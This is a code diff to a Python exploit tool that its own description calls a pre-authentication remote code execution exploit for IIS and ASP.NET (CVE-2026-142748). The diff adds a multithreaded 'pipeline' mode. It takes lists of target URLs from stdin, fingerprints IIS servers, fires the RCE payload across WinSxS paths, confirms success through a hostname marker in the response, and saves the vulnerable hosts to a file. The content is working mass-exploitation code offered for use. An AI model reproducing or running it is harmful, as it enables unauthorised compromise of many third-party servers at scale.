@@ -643,12 +643,100 @@ def interactive(url, timeout=20, verify=False, depth=14, winsxs=None, token="/(X
                 print(c("  │  tip: WAF may be blocking", C.D))
     print(c("  ╰─", C.G))
 
+
+def is_iis(url, timeout=10, verify=False):
+    """Quick check if target is IIS via Server header."""
+    try:
+        status, headers, _ = raw_request(url, "/", timeout, verify)
+        if headers:
+            server = headers.get("Server", headers.get("server", "")).lower()
+            return "iis" in server or "microsoft" in server
+    except Exception:
+        pass
+    return False
+
+def pipeline_scan(timeout=15, verify=False, threads=5, iis_only=False, body=True, raw=True, json_out=False, output=None):
+    """Read URLs from stdin and scan for vulnerability."""
+    import concurrent.futures
+    
+    urls = []
+    for line in sys.stdin:
+        line = line.strip()
+        if line and not line.startswith("#"):
+            if not line.startswith("http"):
+                line = "https://" + line
+            urls.append(line.rstrip("/"))
+    
+    if not urls:
+        print(c("  No URLs provided on stdin", C.R), file=sys.stderr)
+        return
+    
+    print(c(f"  Scanning {len(urls)} targets...", C.C), file=sys.stderr)
+    print(file=sys.stderr)
+    
+    def scan_one(url):
+        # Optional IIS pre-filter
+        if iis_only and not is_iis(url, timeout, verify):
+            return {"url": url, "iis": False, "vulnerable": False}
+        
+        # Vulnerability check - try first 5 WinSxS paths (same as single mode)
+        try:
+            nonce = rand_marker(8)
+            vb = vb_body(nonce)
+            do_req = raw_request if raw else request
+            
+            for dname in WINSXS_DIRS[:5]:
+                path = build_path_dinosn(vb, dname)
+                status, headers, body = do_req(url, path, timeout, verify)
+                
+                if body and b"NEMESIIS-RCE:" in body:
+                    hostname = body.decode(errors="ignore").split("NEMESIIS-RCE:")[1].split()[0][:40]
+                    return {"url": url, "iis": True, "vulnerable": True, "hostname": hostname, "status": status, "winsxs": dname[:40]}
+            
+            return {"url": url, "iis": True, "vulnerable": False, "status": status}
+        except Exception as e:
+            return {"url": url, "iis": None, "vulnerable": False, "error": str(e)}
+    
+    results = []
+    with concurrent.futures.ThreadPoolExecutor(max_workers=threads) as ex:
+        futures = {ex.submit(scan_one, u): u for u in urls}
+        for fut in concurrent.futures.as_completed(futures):
+            res = fut.result()
+            results.append(res)
+            
+            if json_out:
+                print(json.dumps(res), flush=True)
+            else:
+                if res.get("vulnerable"):
+                    print(c(f"  [VULN] {res['url']}  ({res.get('hostname', '')})", C.G), flush=True)
+                elif res.get("iis") and not res.get("vulnerable"):
+                    print(c(f"  [IIS ] {res['url']}  (not vulnerable)", C.Y), flush=True)
+                elif res.get("iis") is False:
+                    print(c(f"  [skip] {res['url']}  (not IIS)", C.D), flush=True)
+                else:
+                    print(c(f"  [fail] {res['url']}", C.R), flush=True)
+    
+    # Summary
+    vuln = sum(1 for r in results if r.get("vulnerable"))
+    iis = sum(1 for r in results if r.get("iis"))
+    print(file=sys.stderr)
+    print(c(f"  Done: {vuln} vulnerable / {iis} IIS / {len(results)} total", C.C), file=sys.stderr)
+
+    # Save vulnerable targets
+    if output and vuln:
+        vulns = [r["url"] for r in results if r.get("vulnerable")]
+        with open(output, "w") as f:
+            for u in vulns:
+                f.write(u + "\n")
+        print(c(f"  Saved {len(vulns)} vulnerable targets to {output}", C.G), file=sys.stderr)
+
+
 # ── Main ────────────────────────────────────────────────
 def main():
     p = argparse.ArgumentParser(
         description="NemesIIS (CVE-2026-142748) — Pre-Auth RCE for IIS + ASP.NET Framework"
     )
-    p.add_argument("-u", "--url", required=True, help="Target base URL")
+    p.add_argument("-u", "--url", help="Target base URL (or use --pipeline)")
     p.add_argument("--timeout", type=int, default=20)
     p.add_argument("--verify", action="store_true", help="Verify TLS cert")
     p.add_argument("--json", action="store_true")
@@ -665,7 +753,28 @@ def main():
     p.add_argument("--winsxs-file", help="Custom WinSxS candidates file")
     p.add_argument("--dry-run", action="store_true", help="Print requests without sending")
     p.add_argument("--nonce", help="Fixed nonce for reproducibility")
+    # Pipeline mode
+    p.add_argument("--pipeline", action="store_true", help="Read URLs from stdin (subfinder|httpx)")
+    p.add_argument("--threads", type=int, default=5, help="Pipeline threads (default 5)")
+    p.add_argument("--iis-only", action="store_true", help="Only scan IIS targets")
+    p.add_argument("-o", "--output", help="Save vulnerable targets to file (pipeline mode)")
     args = p.parse_args()
+
+    # Pipeline mode
+    if args.pipeline or not args.url:
+        if not args.json:
+            print(BANNER)
+        pipeline_scan(
+            timeout=args.timeout,
+            verify=args.verify,
+            threads=args.threads,
+            iis_only=args.iis_only,
+            body=True,
+            raw=args.raw or True,
+            json_out=args.json,
+            output=args.output
+        )
+        return
 
     if not args.json:
         print(BANNER)
